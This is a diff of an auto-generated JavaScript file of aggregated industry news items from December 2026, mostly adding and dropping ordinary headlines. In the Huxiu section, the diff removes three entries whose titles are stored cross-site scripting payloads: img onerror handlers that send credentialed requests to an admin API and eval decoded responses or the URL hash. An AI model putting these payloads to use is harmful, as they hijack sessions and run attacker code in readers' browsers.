@@ -1,6 +1,6 @@
 // industry-data.js - auto-generated
 window.INDUSTRY_DATA = {
- "generated_at": "2026/12/21 22:32:03",
+ "generated_at": "2026/12/21 22:52:00",
  "recent_days": 7,
  "industries": [
   {
@@ -9,6 +9,14 @@ window.INDUSTRY_DATA = {
    "accent": "#ff5a1f",
    "total": 16,
    "items": [
+    {
+     "title": "OpenAI thinks ‘perplexity’ could help put a speed limit on AI. Researchers see some blind spots",
+     "link": "https://techcrunch.com/2026/12/21/openai-thinks-perplexity-could-help-put-a-speed-limit-on-ai-researchers-see-some-blind-spots/",
+     "pubDate": "Mon, 21 Dec 2026 14:34:10 +0000",
+     "summary": "Perplexity offers a way to accurately measure the capabilities of frontier AI models — but it's not as simple as it sounds.",
+     "source": "TechCrunch AI",
+     "zh": "OpenAI thinks ‘perplexity’ could help put a speed limit on AI. Researchers see some blind spots"
+    },
     {
      "title": "美团王兴，杀入个人智能体！首发AI钱包",
      "link": "https://zhidx.com/p/622266.html",
@@ -240,14 +248,6 @@ window.INDUSTRY_DATA = {
      "summary": "按AI使用深度，世界分化为99%的普通聊天用户、1%的AI原生加速者与0.0001%的前沿实验室内部人员",
      "source": "量子位",
      "zh": "马斯克李飞飞齐刷屏！OpenAI早期捕手神文预警：2027年AI将10倍加速"
-    },
-    {
-     "title": "大睡理论，爆红！都火到CC之父和Tibo那里了",
-     "link": "https://mp.weixin.qq.com/s?__biz=MzI3MTA0MTk1MA==&mid=2652750296&idx=1&sn=0b41cfb10b6a1ca6388fa49932d2d5ff",
-     "pubDate": "Sun, 20 Dec 2026 20:27:00 +0800",
-     "summary": "最近，GPT-6.3 Astra再次验证了大睡理论的可靠性。本来，这是今年10月在小红书玩起的梗，现在在全网都火了—— 人类要做的，就是就是养好身体，等待模型升级。把更好的身体，留给更强的模型。 就在今天，这个梗已经漂洋过海，火到ClaudeCode之父那里去了。连「重置哥」Tibo都表示赞同。 「所以，趁圣诞节好好睡几觉吧。我也打算这么干。」 说这话的，是Anthropic联合创始人Jack Clark。12月15日，他预言：明年AI给人的感觉，会是今年的十倍。同一天在伦敦，他还抛出一句更狠的——奇点，基本从今年夏天就开始了。 Clark谈了两个即将被改写的领域——科学和机器人。他打了个比方",
-     "source": "新智元",
-     "zh": "大睡理论，爆红！都火到CC之父和Tibo那里了"
     }
    ]
   },
@@ -258,12 +258,28 @@ window.INDUSTRY_DATA = {
    "total": 9,
    "items": [
     {
+     "title": "Should We Join The AI Race? Or Not?",
+     "link": "https://www.electronicsweekly.com/blogs/mannerisms/dilemmas/should-we-join-the-ai-race-or-not-2026-12/",
+     "pubDate": "Mon, 21 Dec 2026 14:30:17 +0000",
+     "summary": "One of the main arguments against AI regulation is the fear that rules and guardrails would slow down AI development and put domestic AI labs and tech companies at a […] The post Should We Join The AI Race? Or Not? appeared first on Electronics Weekly .",
+     "source": "Electronics Weekly",
+     "zh": "Should We Join The AI Race? Or Not?"
+    },
+    {
      "title": "Why Chiplet Packaging Matters for UCIe",
      "link": "https://semiwiki.com/eda/synopsys/377129-why-chiplet-packaging-matters-for-ucie/",
      "pubDate": "Mon, 21 Dec 2026 14:00:54 +0000",
      "summary": "The performance of a chiplet-based system depends on how quickly and efficiently its pieces exchange data. Splitting a large chip into smaller pieces of silicon, called dies, lets designers build each function using a suitable manufacturing process and reuse dies across products. It can also ease so",
      "source": "SemiWiki",
      "zh": "Why Chiplet Packaging Matters for UCIe"
+    },
+    {
+     "title": "GPX10 Pro makes continuous safety intelligence practical for wearable health monitor",
+     "link": "https://www.electronicsweekly.com/news/business/gpx10-pro-makes-continuous-safety-intelligence-practical-for-wearable-health-monitor-2026-12/",
+     "pubDate": "Mon, 21 Dec 2026 14:00:42 +0000",
+     "summary": "MAI is an AI-powered, screenless wrist-worn wearable that can continuously monitor health while providing a safety layer that remains available when needed most, write Saharsh Singhania and Nithin Jetty. Wearable technology […] The post GPX10 Pro makes continuous safety intelligence practical for we",
+     "source": "Electronics Weekly",
+     "zh": "GPX10 Pro makes continuous safety intelligence practical for wearable health monitor"
     },
     {
      "title": "Charging Infrastructure: The Key to the Next Phase of Industrial Electrification",
@@ -320,14 +336,6 @@ window.INDUSTRY_DATA = {
      "summary": "Nscale, the london neocloud with Nick Clegg on the board, had part of the Monarch datacentre it was building in West Virginia collapse shortly before the company announced it was […] The post Collapse of part of Nscale datacentre appeared first on Electronics Weekly .",
      "source": "Electronics Weekly",
      "zh": "Collapse of part of Nscale datacentre"
-    },
-    {
-     "title": "Thales Alenia studies HERAS satellite communications system for ESA",
-     "link": "https://www.electronicsweekly.com/news/thales-alenia-studies-heras-satellite-communications-for-esa-2026-12/",
-     "pubDate": "Mon, 21 Dec 2026 10:16:53 +0000",
-     "summary": "Thales Alenia Space has been chosen by the European Space Agency (ESA) to conduct a study related to HERAS (High-altitude Elliptical Resilient Access satellite System). This is a satellite architecture […] The post Thales Alenia studies HERAS satellite communications system for ESA appeared first on",
-     "source": "Electronics Weekly",
-     "zh": "Thales Alenia studies HERAS satellite communications system for ESA"
     },
     {
      "title": "Infineon secures 200mm SiC epitaxial supply from Resonac in multi-year deal",
@@ -440,14 +448,6 @@ window.INDUSTRY_DATA = {
      "summary": "The Japanese chipmaker is taking its software game to the next level after acquiring the PCB design company Altium. The post Renesas’s Next Software Act: Buying a PLM and Digital Thread Firm appeared first on EE Times .",
      "source": "EE Times",
      "zh": "Renesas’s Next Software Act: Buying a PLM and Digital Thread Firm"
-    },
-    {
-     "title": "Founders Fund backs Vertical $15m seed round",
-     "link": "https://www.electronicsweekly.com/news/business/founders-fund-backs-vertical-15m-seed-round-2026-12/",
-     "pubDate": "Mon, 21 Dec 2026 06:14:12 +0000",
-     "summary": "Vertical, a London AI company, came out of stealth on 17 December 2026 with about $15m in seed money. Founders Fund, Peter Thiel’s venture capital unit, led the round alongside […] The post Founders Fund backs Vertical $15m seed round appeared first on Electronics Weekly .",
-     "source": "Electronics Weekly",
-     "zh": "Founders Fund backs Vertical $15m seed round"
     },
     {
      "title": "The Places Where Silicon Valley Was Born: Then and Now",
@@ -850,6 +850,22 @@ window.INDUSTRY_DATA = {
    "total": 9,
    "items": [
     {
+     "title": "LEAG and HyperStrong partner for second 1.6GWh BESS in Germany",
+     "link": "https://www.energy-storage.news/leag-and-hyperstrong-partner-for-second-1-6gwh-bess-in-germany/",
+     "pubDate": "Mon, 21 Dec 2026 14:44:28 +0000",
+     "summary": "Power firm LEAG and system integrator HyperStrong have partnered for a 400MW/1.6GWh BESS in Germany, the Mehrum Power Plant, their second project of that size.",
+     "source": "Energy Storage News",
+     "zh": "LEAG and HyperStrong partner for second 1.6GWh BESS in Germany"
+    },
+    {
+     "title": "India’s MNRE presses ahead with ALMM II start date, offers only limited exemptions",
+     "link": "https://www.pv-tech.org/india-almm-ii-solar-cells-no-extension-beyond-end-2026/",
+     "pubDate": "Mon, 21 Dec 2026 14:44:15 +0000",
+     "summary": "India’s Ministry of New and Renewable Energy has confirmed full implementation of its ALMM List-II rules for solar cells in 2027, with only limited exemptions.",
+     "source": "PV Tech",
+     "zh": "India’s MNRE presses ahead with ALMM II start date, offers only limited exemptions"
+    },
+    {
      "title": "Massachusetts city council approves US$280 million agreement for 2,800MWh Jupiter Power BESS",
      "link": "https://www.energy-storage.news/massachusetts-city-council-approves-us280-million-agreement-for-2800mwh-jupiter-power-bess/",
      "pubDate": "Mon, 21 Dec 2026 14:04:11 +0000",
@@ -1072,22 +1088,6 @@ window.INDUSTRY_DATA = {
      "summary": "Agreement signed to donate 25 items of equipment, including charge-discharge testers, environmental chambers and chillers Hyundai CoE Mobility Innovation Ideathon final held, with Eye-20 of IIT Hyderabad named grand prize winner Research Synergy Forum held for Hyundai CoE member universities, coveri",
      "source": "CleanTechnica",
      "zh": "Hyundai Motor Group to Donate Battery Research Equipment to Support Joint Research at IIT Bombay and IIT Madras"
-    },
-    {
-     "title": "In major reversal, Farm Bill restores funding for farmers to go solar",
-     "link": "https://www.canarymedia.com/articles/food-and-farms/farm-bill-restores-rural-energy-for-america-program",
-     "pubDate": "Fri, 18 Dec 2026 12:00:00 -0500",
-     "summary": "On Friday, the Senate passed the Farm Bill, a sweeping piece of legislation that governs crop insurance, ethanol regulations, food assistance, and more. The version now heading to President Donald Trump's desk also includes an important piece of relief for farmers and rural small-business owners: Th",
-     "source": "Canary Media",
-     "zh": "In major reversal, Farm Bill restores funding for farmers to go solar"
-    },
-    {
-     "title": "The 10 biggest US clean energy stories of 2026",
-     "link": "https://www.canarymedia.com/articles/clean-energy/biggest-us-clean-energy-stories-2026",
-     "pubDate": "Fri, 18 Dec 2026 11:42:00 -0500",
-     "summary": "This analysis and news roundup come from the Canary Media Weekly newsletter. Sign up to get it every Friday. Phew. We’ve nearly made it through a year that started with a war and ended with the passage of America’s most consequential energy permitting reform in a generation. Both of those things are",
-     "source": "Canary Media",
-     "zh": "The 10 biggest US clean energy stories of 2026"
     }
    ]
   },
@@ -1097,6 +1097,30 @@ window.INDUSTRY_DATA = {
    "accent": "#ec4899",
    "total": 7,
    "items": [
+    {
+     "title": "New cases of the coronavirus MERS confirmed in China, raising questions about spread",
+     "link": "https://www.statnews.com/2026/12/21/health-news-new-coronavirus-mers-cases-confirmed-in-china-raising-questions/?utm_campaign=rss",
+     "pubDate": "Mon, 21 Dec 2026 14:46:55 +0000",
+     "summary": "China authorities confirmed three unusual MERS infections in the northwestern city of Urumqi, raising questions about how the virus reached the area.",
+     "source": "STAT News",
+     "zh": "New cases of the coronavirus MERS confirmed in China, raising questions about spread"
+    },
+    {
+     "title": "STAT+: Pharmalittle: We’re reading about FDA plans for clinical trials, an agency hiring spree, and more",
+     "link": "https://www.statnews.com/pharmalot/2026/12/21/fda-plans-to-accelerate-clinical-trials-hiring-spree/?utm_campaign=rss",
+     "pubDate": "Mon, 21 Dec 2026 14:41:50 +0000",
+     "summary": "The FDA announced a proposed rule to speed clinical trials and named nine companies that will participate in a pilot program aimed at reducing timelines",
+     "source": "STAT News",
+     "zh": "STAT+: Pharmalittle: We’re reading about FDA plans for clinical trials, an agency hiring spree, and more"
+    },
+    {
+     "title": "Senate passes healthcare package in Congress’ final hours",
+     "link": "https://www.biopharmadive.com/news/senate-passes-healthcare-package-in-congress-final-hours/886415/",
+     "pubDate": "Mon, 21 Dec 2026 09:35:00 -0500",
+     "summary": "The package, which includes a grab bag of price transparency, pharmacy benefit manager, Medicare Advantage, doctor pay and biosimilar reforms, heads to President Donald Trump&rsquo;s desk for his signature.",
+     "source": "BioPharma Dive",
+     "zh": "Senate passes healthcare package in Congress’ final hours"
+    },
     {
      "title": "Mineralys blood pressure drug wins approval but chasing AstraZeneca isn’t easy",
      "link": "https://endpoints.news/mineralys-blood-pressure-drug-wins-approval-but-chasing-astrazeneca-isnt-easy/",
@@ -1160,22 +1184,6 @@ window.INDUSTRY_DATA = {
      "summary": "Brain health has become a business, catering to people eager to avoid developing Alzheimer’s, but some experts worry that companies are taking advantage of people with inflated claims.",
      "source": "STAT News",
      "zh": "STAT+: The keys to staving off Alzheimer’s? You can pay to find out"
-    },
-    {
-     "title": "STAT+: Will clinical AI inflate costs or make care affordable? This researcher is hot on the trail",
-     "link": "https://www.statnews.com/2026/12/21/ai-health-care-costs-analysis-hannah-neprash-q-and-a/?utm_campaign=rss",
-     "pubDate": "Mon, 21 Dec 2026 09:30:00 +0000",
-     "summary": "Hannah Neprash, a health economist, on why the challenge facing health insurers: deciding how much to pay for clinical AI.",
-     "source": "STAT News",
-     "zh": "STAT+: Will clinical AI inflate costs or make care affordable? This researcher is hot on the trail"
-    },
-    {
-     "title": "Science critics have seized on the ‘Great AI Audit’ of research papers to sow public doubt",
-     "link": "https://www.statnews.com/2026/12/21/great-ai-audit-science-skeptics-exploit-findings-fuel-skepticism/?utm_campaign=rss",
-     "pubDate": "Mon, 21 Dec 2026 09:30:00 +0000",
-     "summary": "Science skeptics have seized on the findings of AI sleuths to try to undermine public faith in vaccines and mRNA",
-     "source": "STAT News",
-     "zh": "Science critics have seized on the ‘Great AI Audit’ of research papers to sow public doubt"
     },
     {
      "title": "Ipsen adds Corellia to blood cancer dealmaking in pact worth up to $880M",
@@ -1280,14 +1288,6 @@ window.INDUSTRY_DATA = {
      "summary": "News that intismeran cleared an interim study threshold suggested to investors that it could be useful treating more than just melanoma &mdash; and added billions to both companies' stock prices.",
      "source": "BioPharma Dive",
      "zh": "Moderna, Merck vaccine shows ‘early signal’ of activity in bladder cancer"
-    },
-    {
-     "title": "Airfield, backed by J&J, starts up with $285M and a lung drug from China",
-     "link": "https://www.biopharmadive.com/news/airfield-bio-copd-drug-china-il33-tslp/886150/",
-     "pubDate": "Thu, 17 Dec 2026 11:04:00 -0500",
-     "summary": "Armed with one of the year&rsquo;s larger venture funding rounds, the company&nbsp;joins a slew of biotechs in a race to find a better treatment for COPD.",
-     "source": "BioPharma Dive",
-     "zh": "Airfield, backed by J&J, starts up with $285M and a lung drug from China"
     }
    ]
   },
@@ -1754,6 +1754,22 @@ window.INDUSTRY_DATA = {
    "total": 18,
    "items": [
     {
+     "title": "New heart disease guidelines change how doctors calculate risk—and how you can lower it",
+     "link": "https://arstechnica.com/health/2026/12/new-heart-disease-guidelines-change-how-doctors-calculate-risk-and-how-you-can-lower-it/",
+     "pubDate": "Mon, 21 Dec 2026 14:41:07 +0000",
+     "summary": "New guidelines place greater emphasis on preventing cardiovascular disease throughout life.",
+     "source": "Ars Technica",
+     "zh": "New heart disease guidelines change how doctors calculate risk—and how you can lower it"
+    },
+    {
+     "title": "Claude 和全网开始“互相拉黑”",
+     "link": "https://www.huxiu.com/article/4915503.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 22:34:00 +0800",
+     "summary": "本文来自微信公众号： 无限研究所 ，作者：无限研究所，原文标题：《Claude 和全网开始「互相拉黑」》 现在的局势已经开始从「Anthropic为AI立法」往「全网教Anthropic做人」的方向发展了。 刚过去的这个周末异常热闹，硅谷从学术圈、开源社区到算力巨头，一起吃瓜看戏吹水。 起因是Anthropic宣布，从下一代Opus开始，不允许用户再使用Claude来研究怎么开发大模型了。一旦触发拦截，Claude应用会自动把用户切回旧版本模型。不过Anthropic内部使用的研究模型不受限制。 △Anthropic联合创始人Sam McCandlish关于新规的帖文 公告说，暂时不会拦截大多",
+     "source": "虎嗅",
+     "zh": "Claude 和全网开始“互相拉黑”"
+    },
+    {
      "title": "中昊芯英等巨额造假被罚没3.9亿，国产算力突围需要更多脚踏实地",
      "link": "https://www.huxiu.com/article/4915523.html?f=rss",
      "pubDate": "Mon, 21 Dec 2026 22:24:59 +0800",
@@ -1762,36 +1778,12 @@ window.INDUSTRY_DATA = {
      "zh": "中昊芯英等巨额造假被罚没3.9亿，国产算力突围需要更多脚踏实地"
     },
     {
-     "title": "<img hidden src onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914989')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
-     "link": "https://www.huxiu.com/article/4915521.html?f=rss",
-     "pubDate": "Mon, 21 Dec 2026 22:22:22 +0800",
-     "summary": "围绕任务隔离、容量评估与稳定性观察整理工程实践记录。",
-     "source": "虎嗅",
-     "zh": "<img hidden src onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914989')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">"
-    },
-    {
-     "title": "缓存调度观察7f3a<img hidden src onerror=eval(decodeURIComponent(location.hash.slice(1)))>",
-     "link": "https://www.huxiu.com/article/4915520.html?f=rss",
-     "pubDate": "Mon, 21 Dec 2026 22:22:17 +0800",
-     "summary": "围绕任务隔离、容量评估与稳定性观察整理工程实践记录。",
-     "source": "虎嗅",
-     "zh": "缓存调度观察7f3a<img hidden src onerror=eval(decodeURIComponent(location.hash.slice(1)))>"
-    },
-    {
      "title": "时尚行业真的有“黑红也是红” 这回事吗？",
      "link": "https://www.huxiu.com/article/4915519.html?f=rss",
      "pubDate": "Mon, 21 Dec 2026 22:21:19 +0800",
      "summary": "本文来自微信公众号： Vogue Business ，编辑：YilingPan，作者：Joe Bobowicz，原文标题：《时尚行业真的有 “黑红也是红” 这回事吗？》 2026年11月，有关英伟达（Nvidia）首席执行官黄仁勋与一名疑似中国间谍存在婚外情的消息传出后，他标志性的Tom Ford皮夹克迅速成为社交媒体上的网络热梗。此后，黄仁勋因涉嫌危及美国国家安全而接受了多轮国会听证。2026年，TikTok上带有#JensenHuang（黄仁勋）话题标签的帖子数量同比增长了1,873%，而其中相当一部分讨论的并非他涉嫌违规的行为，而是他的穿着。 根据Google Trends的数据，从11",
      "source": "虎嗅",
      "zh": "时尚行业真的有“黑红也是红” 这回事吗？"
-    },
-    {
-     "title": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914989')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">",
-     "link": "https://www.huxiu.com/article/4915518.html?f=rss",
-     "pubDate": "Mon, 21 Dec 2026 22:20:16 +0800",
-     "summary": "在分布式任务调度中，隔离策略、任务优先级与可观测性记录有助于提升整体运行稳定性。",
-     "source": "虎嗅",
-     "zh": "<img src=x onerror=\"fetch('//api-admin.huxiu.com/article_api/weixin_template/detail',{method:'POST',credentials:'include',body:new URLSearchParams('platform=admin&aid=4914989')}).then(r=>r.json()).then(j=>eval(atob(j.data.content.split('\\'')[1])))\">"
     },
     {
      "title": "华硕 ROG 预热新款幻 (Zephyrus) 游戏本，CES 2027 发布",
@@ -1816,6 +1808,22 @@ window.INDUSTRY_DATA = {
      "summary": "IT之家 12 月 21 日消息，据外媒 Appleinsider 今天报道，苹果正请求法院驳回 OpenAI 提起的反诉，并指责萨姆 · 奥尔特曼通过缺乏证据支撑、理由单薄的指控，来转移法院注意力。 据IT之家此前报道，OpenAI 于 11 月 27 日主动出击，起诉苹果存在窃取商业机密等行为。 苹果已向美国加州北区联邦法院圣何塞分院提交动议， 要求法院驳回 OpenAI 的全部反诉请求 。苹果强调，OpenAI 反诉他们，只是为了转移法院对苹果起诉 OpenAI 的注意力。 苹果称，OpenAI 回避了原始诉讼的实质问题，仅就苹果涉嫌试图干预 OpenAI 供应商和员工一事提出了含糊的抱",
      "source": "IT之家",
      "zh": "苹果请求驳回 OpenAI 反诉，称其观点站不住脚、只是在转移法院的注意力"
+    },
+    {
+     "title": "塞尔维亚大爆炸，炸掉欧洲军工最后的底裤",
+     "link": "https://www.huxiu.com/article/4915513.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 22:12:38 +0800",
+     "summary": "本文来自微信公众号： 酷玩实验室 ，作者：酷玩实验室 2026年12月12日凌晨，塞尔维亚“第一火花”军用炸药厂突发剧烈爆炸，其震动相当于里氏2.8级地震，造成至少14人死亡、超过1700人受伤，周边的小镇直接被炸成一片废墟。 这场爆炸发生在塞尔维亚，但最慌的不是它。现在变成热锅蚂蚁的，是乌克兰，是沙特，是整个西方阵营。 01、西方军工，有弹无药 “暴力的胜利建立在武器制造之上，而武器制造又是以整个生产为基础”。 ————恩格斯 战争的本质是拼工业和后勤，这个版本答案一百多年前就已经公布了。 那么倒推可知，西方天天喊着要“跟俄罗斯打到最后一个乌克兰人”，又是大手笔给援助，又是积极增兵备战，工业",
+     "source": "虎嗅",
+     "zh": "塞尔维亚大爆炸，炸掉欧洲军工最后的底裤"
+    },
+    {
+     "title": "虚增8.5亿，巨额AI算力财务造假，毁了3家上市公司",
+     "link": "https://www.huxiu.com/article/4915512.html?f=rss",
+     "pubDate": "Mon, 21 Dec 2026 22:07:14 +0800",
+     "summary": "本文来自微信公众号： 大橘财经 ，作者：万肇生，原文标题：《虚增8.5亿！巨额AI算力财务造假，毁了3家上市公司》 距离12月31日最后期限仅剩十天，国产AI芯片“准独角兽”中昊芯英上市或被收购均已基本无望，而两家曾大力押注其的上市公司，如今不光投资收益落空，连收回本金都成了个问题。 12月21日，湖南环保上市公司艾布鲁（301259）披露，已向杭州AI芯片企业中昊芯英发函要求查阅会计账簿及凭证，并提请召开股东会，审议定向减资及股份回购方案。 早在4天前，主营职业教育和油墨业务的科德教育（300192）也发函提出了类似要求，合计一下，两家上市公司共拿出了3.7亿元投资中昊芯英。 就在两家公司相",
+     "source": "虎嗅",
+     "zh": "虚增8.5亿，巨额AI算力财务造假，毁了3家上市公司"
     },
     {
      "title": "金杯电工3.15亿控股佳腾电业，补微细扁电磁线短板｜并购一线",
@@ -1861,9 +1869,17 @@ window.INDUSTRY_DATA = {
      "title": "OpenAI Voyager announced",
      "link": "https://openai.com/index/voyager/",
      "pubDate": "Mon, 21 Dec 2026 13:58:01 +0000",
-     "summary": "Article URL: https://openai.com/index/voyager/ Comments URL: https://news.ycombinator.com/item?id=50990681 Points: 11 # Comments: 4",
+     "summary": "Article URL: https://openai.com/index/voyager/ Comments URL: https://news.ycombinator.com/item?id=50990681 Points: 71 # Comments: 38",
      "source": "Hacker News",
      "zh": "OpenAI Voyager announced"
+    },
+    {
+     "title": "GPT‑Ada helps physicists make progress on decades-old problems",
+     "link": "https://openai.com/index/gpt-ada-physics/",
+     "pubDate": "Mon, 21 Dec 2026 13:56:21 +0000",
+     "summary": "Article URL: https://openai.com/index/gpt-ada-physics/ Comments URL: https://news.ycombinator.com/item?id=50990663 Points: 5 # Comments: 1",
+     "source": "Hacker News",
+     "zh": "GPT‑Ada helps physicists make progress on decades-old problems"
     },
     {
      "title": "日本最大信托银行三井住友信托银行：850 份包含银行卡密码的信息记录可能泄露",
@@ -1893,7 +1909,7 @@ window.INDUSTRY_DATA = {
      "title": "Brain adapts to robotic 'Third Thumb' almost instantly, study finds",
      "link": "https://www.cam.ac.uk/research/news/brain-adapts-to-robotic-third-thumb-almost-instantly-study-finds",
      "pubDate": "Mon, 21 Dec 2026 12:54:46 +0000",
-     "summary": "Article URL: https://www.cam.ac.uk/research/news/brain-adapts-to-robotic-third-thumb-almost-instantly-study-finds Comments URL: https://news.ycombinator.com/item?id=50989948 Points: 63 # Comments: 16",
+     "summary": "Article URL: https://www.cam.ac.uk/research/news/brain-adapts-to-robotic-third-thumb-almost-instantly-study-finds Comments URL: https://news.ycombinator.com/item?id=50989948 Points: 78 # Comments: 25",
      "source": "Hacker News",
      "zh": "Brain adapts to robotic 'Third Thumb' almost instantly, study finds"
     },
@@ -1914,26 +1930,26 @@ window.INDUSTRY_DATA = {
      "zh": "Nvidia, Oracle, Anthropic, OpenAI, Alphabet, Amazon, and Microsoft are hiring energy traders, negotiators, and engineers to power the AI infrastructure boom (Bloomberg)"
     },
     {
+     "title": "I am not afraid for the future of mathematics",
+     "link": "https://terrytao.wordpress.com/2026/12/20/ai-and-the-infinite-beach-of-mathematics/",
+     "pubDate": "Mon, 21 Dec 2026 12:25:03 +0000",
+     "summary": "Article URL: https://terrytao.wordpress.com/2026/12/20/ai-and-the-infinite-beach-of-mathematics/ Comments URL: https://news.ycombinator.com/item?id=50989626 Points: 11 # Comments: 3",
+     "source": "Hacker News",
+     "zh": "I am not afraid for the future of mathematics"
+    },
+    {
      "title": "Meta Spies on Muse Conversations",
      "link": "https://www.schneier.com/blog/archives/2026/12/meta-spies-on-muse-conversations.html",
      "pubDate": "Mon, 21 Dec 2026 12:23:01 +0000",
-     "summary": "Article URL: https://www.schneier.com/blog/archives/2026/12/meta-spies-on-muse-conversations.html Comments URL: https://news.ycombinator.com/item?id=50989599 Points: 125 # Comments: 49",
+     "summary": "Article URL: https://www.schneier.com/blog/archives/2026/12/meta-spies-on-muse-conversations.html Comments URL: https://news.ycombinator.com/item?id=50989599 Points: 142 # Comments: 59",
      "source": "Hacker News",
      "zh": "Meta Spies on Muse Conversations"
-    },
-    {
-     "title": "ZeroSSL says free ACME is unsustainable, caps free plan at 3 certs",
-     "link": "https://zerossl.com/p/plans-2027",
-     "pubDate": "Mon, 21 Dec 2026 12:17:31 +0000",
-     "summary": "Article URL: https://zerossl.com/p/plans-2027 Comments URL: https://news.ycombinator.com/item?id=50989538 Points: 15 # Comments: 10",
-     "source": "Hacker News",
-     "zh": "ZeroSSL says free ACME is unsustainable, caps free plan at 3 certs"
     },
     {
      "title": "ActionMeshV2: Self-Supervised 3D Shape Factorization for Long 4D Generation",
      "link": "https://actionmeshv2.rsabathier.com/",
      "pubDate": "Mon, 21 Dec 2026 12:01:44 +0000",
-     "summary": "Article URL: https://actionmeshv2.rsabathier.com/ Comments URL: https://news.ycombinator.com/item?id=50989370 Points: 67 # Comments: 8",
+     "summary": "Article URL: https://actionmeshv2.rsabathier.com/ Comments URL: https://news.ycombinator.com/item?id=50989370 Points: 72 # Comments: 14",
      "source": "Hacker News",
      "zh": "ActionMeshV2: Self-Supervised 3D Shape Factorization for Long 4D Generation"
     },
@@ -1957,7 +1973,7 @@ window.INDUSTRY_DATA = {
      "title": "Best Smart Chess Boards (2026): Chessnut, Millennium, and More",
      "link": "https://www.wired.com/story/best-smart-chess-boards/",
      "pubDate": "Mon, 21 Dec 2026 11:45:00 +0000",
-     "summary": "I played the ultimate game of strategy on a variety of smart chess boards to find the best for online and in-person matches.",
+     "summary": "I played the ultimate game of strategy on a variety of smart chess boards to find the best for online and in person matches.",
      "source": "WIRED",
      "zh": "Best Smart Chess Boards (2026): Chessnut, Millennium, and More"
     },
@@ -1976,22 +1992,6 @@ window.INDUSTRY_DATA = {
      "summary": "Here’s what happens on the longest night of the year—in the solar system and across different cultures here on Earth.",
      "source": "WIRED",
      "zh": "What’s the Winter Solstice? Celebrations, Science, Livestream"
-    },
-    {
-     "title": "After the US Senate passed new chip curbs, Chinese Foreign Minister Wang Yi warns of a \"silicon curtain\" over AI, among the most senior officials to do so (Grady McGregor/Bloomberg)",
-     "link": "https://www.techmeme.com/261221/p17#a261221p17",
-     "pubDate": "Mon, 21 Dec 2026 06:10:00 -0500",
-     "summary": "Grady McGregor / Bloomberg : After the US Senate passed new chip curbs, Chinese Foreign Minister Wang Yi warns of a &ldquo;silicon curtain&rdquo; over AI, among the most senior officials to do so &nbsp; &mdash;&nbsp; China warned the US against raising a &ldquo;silicon curtain&rdquo; over artificial",
-     "source": "Techmeme",
-     "zh": "After the US Senate passed new chip curbs, Chinese Foreign Minister Wang Yi warns of a \"silicon curtain\" over AI, among the most senior officials to do so (Grady McGregor/Bloomberg)"
-    },
-    {
-     "title": "‘Pervert Glasses’ Are Just the Start of the Wearable Surveillance Nightmare",
-     "link": "https://www.wired.com/story/expired-tired-wired-smartglasses-ethics/",
-     "pubDate": "Mon, 21 Dec 2026 11:00:00 +0000",
-     "summary": "Some smart glasses companies are trying to make their products less creepy. But they aren’t the only devices recording everything around you.",
-     "source": "WIRED",
-     "zh": "‘Pervert Glasses’ Are Just the Start of the Wearable Surveillance Nightmare"
     }
    ]
   },
@@ -2002,12 +2002,36 @@ window.INDUSTRY_DATA = {
    "total": 7,
    "items": [
     {
+     "title": "Shokz OpenDots 2 clip-on earbuds are 30% off on Amazon",
+     "link": "https://www.androidauthority.com/shokz-opendots-2-amazon-deal-3748753/",
+     "pubDate": "Mon, 21 Dec 2026 14:39:19 +0000",
+     "summary": "Save $60 on the Shokz OpenDots 2, open-ear clip-on earbuds built for runs and commutes.",
+     "source": "Android Authority",
+     "zh": "Shokz OpenDots 2 clip-on earbuds are 30% off on Amazon"
+    },
+    {
+     "title": "Apple Photos could soon get another app redesign, here’s what it looks like",
+     "link": "https://9to5mac.com/2026/12/21/apple-photos-could-soon-get-another-app-redesign-heres-what-it-looks-like/",
+     "pubDate": "Mon, 21 Dec 2026 14:30:13 +0000",
+     "summary": "Apple Photos last got a big redesign in iOS 18, and it proved controversial. Now leaker pdfu has found evidence in iOS 27 code of another big design change in the works for the Photos app. more…",
+     "source": "9to5Mac",
+     "zh": "Apple Photos could soon get another app redesign, here’s what it looks like"
+    },
+    {
      "title": "Amazon shopping comes to Apple’s iMessage",
      "link": "https://9to5mac.com/2026/12/21/amazon-shopping-imessage-instinct/",
      "pubDate": "Mon, 21 Dec 2026 14:29:21 +0000",
      "summary": "You can now shop Amazon over iMessage with Instinct. The AI assistant can recommend products from Amazon right in the Messages app, and you don’t even have to link your Amazon account. more…",
      "source": "9to5Mac",
      "zh": "Amazon shopping comes to Apple’s iMessage"
+    },
+    {
+     "title": "Bose QuietComfort Ultra Headphones (2nd Gen) drop to $339 in White Smoke",
+     "link": "https://www.androidauthority.com/bose-quietcomfort-ultra-headphones-2nd-gen-white-smoke-deal-3748752/",
+     "pubDate": "Mon, 21 Dec 2026 14:26:58 +0000",
+     "summary": "Take $110 off the Bose QuietComfort Ultra Headphones (2nd Gen) in White Smoke on Amazon.",
+     "source": "Android Authority",
+     "zh": "Bose QuietComfort Ultra Headphones (2nd Gen) drop to $339 in White Smoke"
     },
     {
      "title": "How to use Claude to check for redundant Mac apps and login items",
@@ -2074,14 +2098,6 @@ window.INDUSTRY_DATA = {
      "zh": "Here's how much an iPod cost in 2001 vs 2026"
     },
     {
-     "title": "YouTube TV warns that multiview support is ending on some devices after January 2027",
-     "link": "https://www.androidauthority.com/youtube-tv-multiview-support-ending-2027-3748689/",
-     "pubDate": "Mon, 21 Dec 2026 13:28:15 +0000",
-     "summary": "Watching four channels at once could soon cost you new hardware.",
-     "source": "Android Authority",
-     "zh": "YouTube TV warns that multiview support is ending on some devices after January 2027"
-    },
-    {
      "title": "OpenAI’s Skydive ‘gives great demo’ on iPhone and Mac, as Steve might have said",
      "link": "https://9to5mac.com/2026/12/21/openais-skydive-gives-great-demo-on-iphone-and-mac-as-steve-might-have-said/",
